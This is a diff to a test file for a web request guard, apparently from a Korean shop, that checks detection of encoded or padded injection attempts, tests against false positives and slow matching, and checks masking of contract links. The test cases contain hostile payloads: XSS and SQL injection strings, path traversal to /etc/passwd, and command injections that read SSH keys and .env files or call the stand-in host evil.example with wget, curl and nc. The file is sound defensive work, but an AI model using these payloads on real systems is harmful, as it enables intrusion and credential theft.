@@ -1,5 +1,5 @@
 import { describe, expect, it } from 'vitest'
-import { detectRequest } from '$lib/server/guard/signatures'
+import { detectRequest, queryForRecord } from '$lib/server/guard/signatures'
 import { scorePromptInjection } from '$lib/server/guard/promptInjection'
 import { normalizeIp, isPrivateIp, parseIpList } from '$lib/server/guard/ip'
 import { createBurstDetector } from '$lib/server/guard/burst'
@@ -41,6 +41,66 @@ describe('detectRequest', () => {
     expect(sigs({ path: '/_app/immutable/a.js', userAgent: 'sqlmap' })).toEqual([])
     expect(sigs({ path: '/api/webhooks/toss', search: '?a=union select 1', userAgent: '' })).toEqual([])
     expect(sigs({ path: '/api/cron/dhero-sync', userAgent: '' })).toEqual([])
+  })
+})
+
+describe('detectRequest — 주소를 깨뜨리거나 늘려서 피해 가는 요청', () => {
+  it.each([
+    ['?q=%3Cscript%3E&z=%', 'inj_xss_script'],
+    ['?z=%zz&q=%3Cscript%3E', 'inj_xss_script'],
+    ['?z=%ED%A0%80&q=%253Cscript%253E', 'inj_xss_script'],
+    ['?q=1%20union%20select%202&z=%', 'inj_sql_union'],
+    ['?f=..%2f..%2fetc%2fpasswd&z=%', 'inj_path_traversal'],
+    ["?q='+or+1=1", 'inj_sql_tautology'],
+    ['?q=1;+drop+table+users', 'inj_sql_stacked'],
+    ['?q=<svg a="<" onload=alert(1)>', 'inj_xss_script'],
+    ['?q=1;truncate table users', 'inj_sql_stacked'],
+    ['?q=1;drop database shop', 'inj_sql_stacked'],
+    ['?q=1 and sleep(5)', 'inj_sql_time'],
+    ['?q=1 and benchmark( 1000000 ,md5(1))', 'inj_sql_time'],
+    ['?u=javascript:alert(1)', 'inj_xss_script'],
+    ['?u=javascript://%0aalert`1`', 'inj_xss_script'],
+    ['?q=a;cat ~/.ssh/id_rsa', 'inj_cmd_exec'],
+    ['?q=a|sh -c id', 'inj_cmd_exec'],
+    ['?q=a;wget evil.example/x.sh', 'inj_cmd_exec'],
+    ['?q=a;curl http://evil.example', 'inj_cmd_exec'],
+    ['?q=a;nc 10.0.0.1 4444', 'inj_cmd_exec'],
+    ['?q=a;cat .env', 'inj_cmd_exec'],
+    [`?q=<img ${'a'.repeat(3000)} onerror=alert(1)>`, 'inj_xss_script'],
+  ])('%s', (search, sig) => {
+    expect(sigs({ search })).toContain(sig)
+  })
+  it('앞을 길게 채우거나 그림 파일 주소로 꾸며도 잡는다', () => {
+    expect(sigs({ search: `?z=${'a'.repeat(9000)}&q=%3Cscript%3E` })).toContain('inj_xss_script')
+    expect(sigs({ path: '/products/x.png', search: '?q=%3Cscript%3E' })).toContain('inj_xss_script')
+    expect(sigs({ path: '/products/x.png', search: '?w=640&v=3' })).toEqual([])
+    expect(sigs({ path: '/x.png', userAgent: 'sqlmap' })).toEqual([])
+  })
+  it('정상 검색어·주소는 깨진 글자가 섞여도 징후가 없다', () => {
+    for (const q of ['50% 할인', '100%', '%', '20%+10% 쿠폰', 'sony+a7m4', 'C++', '24-70mm f/2.8', '캐논 R5 & 렌즈', "it's 렌즈", '"1 or 2대"', '카메라; 조명', '가격 <100000', 'A7M4 (바디)', 'select 조명', 'union 마이크', '드론/짐벌', '../', 'sh 마이크 | 무선', '1+1=2', '3 and 4월 예약',
+      'ND필터; nc 필터', '삼각대 & cat 케이블', 'A7M4 | sh 마이크', '케이블 & cat 6', 'drop; drop 케이블', 'sleep (1인용', 'javascript : 책', 'javascript: 책', 'javascript:']) {
+      const want = q === '../' ? ['inj_path_traversal'] : []
+      for (const enc of [q, encodeURIComponent(q), encodeURIComponent(q).replace(/%20/g, '+')]) expect(sigs({ path: '/products/search', search: `?q=${enc}&sort=new` }), q).toEqual(want)
+    }
+  })
+  it('아주 긴 주소·기기 정보가 와도 오래 걸리지 않는다', () => {
+    const median = (f: () => void): number => {
+      const t = Array.from({ length: 5 }, () => { const s = performance.now(); f(); return performance.now() - s })
+      return t.sort((a, b) => a - b)[2]
+    }
+    for (const unit of ['<svg ', '<img ', '<', "' ", 'union ', '; ', '%', '%3Csvg%20', '%253C', '../', '{{ ', '${ ', 'or ', ' ', 'update a ', '+', '%252541%FFx', '%252541%E0x', '%E0x', 'javascript:', ';cat ', ';cat a', 'sleep(1']) {
+      const long = unit.repeat(Math.floor(64000 / unit.length))
+      expect(median(() => sigs({ search: `?q=${long}` })), unit).toBeLessThan(25)
+      expect(median(() => sigs({ path: `/${long}` })), unit).toBeLessThan(25)
+    }
+    expect(median(() => sigs({ userAgent: 'FacebookBot'.repeat(6000) }))).toBeLessThan(10)
+  })
+})
+
+describe('queryForRecord — 주소 안의 열람 링크', () => {
+  it('계약서·점검표 링크 값은 가리고 나머지는 남긴다', () => {
+    const t = 'a1b2c3d4'.repeat(6)
+    expect(queryForRecord(`?redirect=/contract/${t}&x=%2Fapi%2Fcontracts%2F${t}%2Fsign&y=/contract/signed`)).toBe('?redirect=/contract/***&x=/api/contracts/***/sign&y=/contract/signed')
   })
 })
 
